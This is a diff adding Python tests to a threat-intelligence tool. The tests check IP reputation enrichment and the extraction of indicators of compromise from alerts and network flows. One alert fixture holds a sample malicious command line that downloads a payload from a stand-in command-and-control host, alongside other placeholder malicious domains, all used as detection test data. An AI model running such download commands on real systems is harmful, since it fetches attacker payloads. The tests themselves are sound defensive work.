@@ -440,3 +440,91 @@ async def test_partial_clean_is_short_cached_and_does_not_erase_known_bad(db_ses
     )).first()
     remaining = (rec.cached_until - datetime.now(timezone.utc)).total_seconds()
     assert remaining <= 360
+
+
+@pytest.mark.asyncio
+async def test_partial_malicious_does_not_erase_existing_proof_details(db_session, monkeypatch):
+    ip = f"203.0.113.{uuid.uuid4().int % 200 + 1}"
+    db_session.add(IPReputation(
+        ip_address=ip, label="malicious", confidence=90, source="seed",
+        details={"original": "proof"},
+    ))
+    await db_session.commit()
+
+    async def partial_malicious(target, db=None):
+        return {"target": target, "fetched_at": datetime.now(timezone.utc).isoformat(), "sources": {
+            "virustotal": {"malicious": 5, "suspicious": 0, "harmless": 3, "undetected": 2},
+            "abuseipdb": {"error": "rate_limited", "status": 429},
+            "shodan": {"country": "NL", "org": "Example"},
+        }}
+
+    monkeypatch.setattr(sentinelx, "fetch_ip_info", partial_malicious)
+    verdict, _ = await sentinelx.enrich_ip(db_session, ip, fetch_missing=True)
+    await db_session.commit()
+    assert verdict["label"] == "malicious" and verdict["degraded"] is True
+    rep = (await db_session.execute(
+        IPReputation.__table__.select().where(IPReputation.ip_address == ip)
+    )).first()
+    assert rep.label == "malicious" and rep.confidence == 90
+    assert rep.details == {"original": "proof"}
+
+
+def test_detailed_alert_extraction_tracks_fields_urls_hashes_and_cmdline():
+    from app.database.models import Alert
+
+    digest = "a" * 64
+    alert = Alert(
+        agent_id="00000000-0000-0000-0000-000000000001",
+        severity="HIGH",
+        process_name="curl.exe",
+        event_type="PROCESS_CREATED",
+        description="connection to 45.33.32.157 and https://evil-domain.example/dropper",
+        process_path=r"C:\Temp\curl.exe",
+        evidence={
+            "process": {
+                "cmdline": "curl https://c2.evil.example/beacon -o x.bin",
+                "pid": 4242,
+            },
+            "urls": ["https://url-only.example/beacon"],
+            "artifact": {"sha256": digest, "name": "x.bin"},
+            "dns_qname": "c2.evil.example",
+            "src_ip": "10.0.0.5",
+        },
+    )
+    detailed = sentinelx.extract_alert_indicators_detailed(alert)
+    assert "45.33.32.157" in detailed["ips"]
+    assert "10.0.0.5" not in detailed["ips"]
+    assert "evil-domain.example" in detailed["domains"]
+    assert "c2.evil.example" in detailed["domains"]
+    assert "url-only.example" in detailed["domains"]
+    assert "https://url-only.example/beacon" in detailed["urls"]
+    assert digest in detailed["hashes"]
+    assert detailed["field_sources"]["ips"]["45.33.32.157"] == ["description"]
+    assert detailed["field_sources"]["domains"]["url-only.example"] == ["evidence.urls[0]"]
+    assert detailed["field_sources"]["domains"]["c2.evil.example"] == [
+        "evidence.dns_qname", "evidence.process.cmdline",
+    ]
+    assert detailed["field_sources"]["hashes"][digest] == ["evidence.artifact.sha256"]
+    assert "evidence.process.cmdline" in detailed["indicator_fields"]
+    assert detailed["source_command_line"].startswith("curl https://c2.evil.example")
+    ips, domains = sentinelx.extract_alert_indicators(alert)
+    assert ips == detailed["ips"] and domains == detailed["domains"]
+
+
+def test_flow_extraction_scans_dns_answers_url_and_host_fields():
+    data = {
+        "dst_ip": "45.33.32.160",
+        "src_ip": "10.0.0.7",
+        "dns_qname": "c2.example",
+        "dns_answers": ["cdn.example", "10.1.1.1", "*.bad.example"],
+        "http_host": "Host.Evil.Example.",
+        "sni": "tls.example",
+        "url": "https://urlhost.example/path",
+    }
+    indicators = sentinelx.extract_flow_indicators(data)
+    domains = {value for kind, value, _ in indicators if kind == "domain"}
+    assert {"c2.example", "cdn.example", "bad.example", "host.evil.example",
+            "tls.example", "urlhost.example"} <= domains
+    assert all(not value.endswith(".local") for value in domains)
+    assert ("ip", "45.33.32.160", "dst") in indicators
+    assert ("ip", "10.0.0.7", "src") not in indicators
